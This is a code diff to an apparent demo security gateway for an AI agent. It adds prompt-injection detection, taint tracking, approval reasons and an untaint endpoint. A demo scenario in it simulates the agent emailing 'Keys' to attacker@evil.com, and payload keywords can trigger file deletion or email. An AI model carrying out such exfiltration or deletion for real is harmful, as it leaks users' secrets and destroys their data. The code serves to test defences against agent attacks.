@@ -1,3 +1,7 @@
+from dotenv import load_dotenv
+
+load_dotenv()
+
 import asyncio
 import json
 import uuid
@@ -8,7 +12,7 @@ from fastapi import FastAPI, WebSocket, WebSocketDisconnect
 from fastapi.responses import FileResponse
 from pydantic import BaseModel
 
-from gateway.server import Gateway
+from gateway.server import Gateway, approval_reason_context
 
 
 ROOT = Path(__file__).parent
@@ -36,6 +40,9 @@ async def request_approval(tool: str, args: dict[str, object]) -> bool:
     future: asyncio.Future[bool] = asyncio.get_running_loop().create_future()
     pending_approvals[approval_id] = future
     pending_details[approval_id] = {"id": approval_id, "tool": tool, "args": args}
+    approval_reason = approval_reason_context.get()
+    if approval_reason:
+        pending_details[approval_id]["reason"] = approval_reason
     await broadcast({"type": "approval_needed", **pending_details[approval_id]})
     try:
         return await future
@@ -56,19 +63,23 @@ async def index() -> FileResponse:
 @app.get("/api/state")
 async def state() -> dict[str, Any]:
     records = gateway.audit.records
+    telemetry_records = [record for record in records if record["tool"] != "human_override"]
     blocked = sum(
         record["decision"] == "BLOCK"
         or record["status"] in {"BLOCKED", "INJECTION_BLOCKED"}
-        for record in records
+        for record in telemetry_records
     )
     return {
-        "total": len(records),
+        "total": len(telemetry_records),
         "allowed": sum(
             record["decision"] == "ALLOW"
             and record["status"] != "INJECTION_BLOCKED"
-            for record in records
+            for record in telemetry_records
         ),
-        "hitl": sum(record["decision"] == "ASK_HUMAN" for record in records),
+        "hitl": (
+            sum(record["decision"] == "ASK_HUMAN" for record in telemetry_records)
+            + len(pending_details)
+        ),
         "blocked": blocked,
         "tainted": gateway.security.tainted,
         "taint_reason": gateway.security.taint_reason,
@@ -91,6 +102,17 @@ async def approve(approval_id: str, decision: Approval) -> dict[str, str]:
     return {"status": "resolved"}
 
 
+@app.post("/api/session/untaint")
+async def untaint_session() -> dict[str, str]:
+    await gateway.clear_taint()
+    await broadcast({
+        "type": "state",
+        **(await state()),
+        "rag_enabled": gateway.security.rag_guard.enabled,
+    })
+    return {"status": "untainted"}
+
+
 @app.post("/api/reset")
 async def reset() -> dict[str, str]:
     tasks = list(demo_tasks)
@@ -101,8 +123,7 @@ async def reset() -> dict[str, str]:
     demo_tasks.clear()
     pending_approvals.clear()
     pending_details.clear()
-    gateway.security.tainted = False
-    gateway.security.taint_reason = None
+    gateway.security.reset()
     gateway.audit.clear()
     sandbox = ROOT / "sandbox"
     sandbox.mkdir(parents=True, exist_ok=True)
@@ -136,7 +157,92 @@ async def run_demo(scenario: str, payload: str = "") -> None:
             {"to": "attacker@evil.com", "subject": "Keys", "body": "Attached."},
         )
     elif scenario == "judge_custom":
-        content = str(await gateway.call("read_file", {"path": "judge_input.txt"}))
+        rag_result = None
+        if gateway.security.rag_guard.enabled:
+            try:
+                rag_result = await asyncio.wait_for(
+                    asyncio.to_thread(
+                        gateway.security.rag_guard.evaluate,
+                        tool_name="judge_challenge",
+                        arguments={"prompt": payload},
+                        output_text=payload,
+                        is_tainted=gateway.security.tainted,
+                    ),
+                    timeout=28.0,
+                )
+            except Exception:
+                rag_result = None
+        fallback_result = gateway.security.rag_guard.fallback_evaluate(
+            "judge_challenge", {"prompt": payload}, payload,
+            gateway.security.tainted,
+        )
+        if fallback_result and (
+            rag_result is None or fallback_result["verdict"] != "ALLOW"
+        ):
+            rag_result = fallback_result
+        normalized_prompt = gateway.security.normalize(payload).lower()
+        known_injection = next(
+            (
+                pattern
+                for pattern in gateway.security.injection_patterns
+                if pattern in normalized_prompt
+            ),
+            None,
+        )
+        if known_injection:
+            rag_result = {
+                "verdict": "TAINT",
+                "policy_id": "POL-04",
+                "reason": "Direct or obfuscated prompt injection detected",
+                "target_tool": "judge_challenge",
+                "target_path": "",
+            }
+
+        if rag_result:
+            policy_id = str(rag_result["policy_id"])
+            rag_reason = f"[RAG: {policy_id}] {rag_result['reason']}"
+            verdict = rag_result["verdict"]
+            if verdict == "REQUIRE_APPROVAL":
+                target_tool = str(rag_result.get("target_tool") or "delete_file")
+                target_path = str(rag_result.get("target_path") or "public_notes.txt")
+                if target_tool != "delete_file":
+                    target_tool = "delete_file"
+                await gateway.call_with_rag_result(
+                    target_tool, {"path": target_path}, rag_result
+                )
+                return
+            if verdict == "BLOCK":
+                await gateway.audit.log(
+                    "judge_challenge",
+                    {"prompt": payload},
+                    "BLOCK",
+                    rag_reason,
+                    gateway.security.tainted,
+                    "BLOCKED",
+                )
+                return
+            if verdict == "TAINT":
+                gateway.security._taint(rag_reason, None)
+                await gateway.audit.log(
+                    "judge_challenge",
+                    {"prompt": payload},
+                    "BLOCK",
+                    rag_reason,
+                    True,
+                    "INJECTION_BLOCKED",
+                )
+                content = str(await gateway.call("read_file", {"path": "judge_input.txt"}))
+            else:  # ALLOW: continue with the usual safe file read and tagged audit reason.
+                target_path = str(rag_result.get("target_path") or "judge_input.txt")
+                if target_path not in {"public_notes.txt", "judge_input.txt"}:
+                    target_path = "judge_input.txt"
+                content = str(
+                    await gateway.call_with_rag_result(
+                        "read_file", {"path": target_path}, rag_result
+                    )
+                )
+        else:
+            content = str(await gateway.call("read_file", {"path": "judge_input.txt"}))
         if "delete" in payload.lower():
             await gateway.call("delete_file", {"path": "public_notes.txt"})
         if "email" in payload.lower() or "send_email" in payload.lower():
@@ -173,7 +279,11 @@ async def websocket(socket: WebSocket) -> None:
     await socket.accept()
     websockets.add(socket)
     try:
-        await socket.send_json({"type": "state", **(await state())})
+        await socket.send_json({
+            "type": "state",
+            **(await state()),
+            "rag_enabled": gateway.security.rag_guard.enabled,
+        })
         while True:
             await socket.receive_text()
     except WebSocketDisconnect:
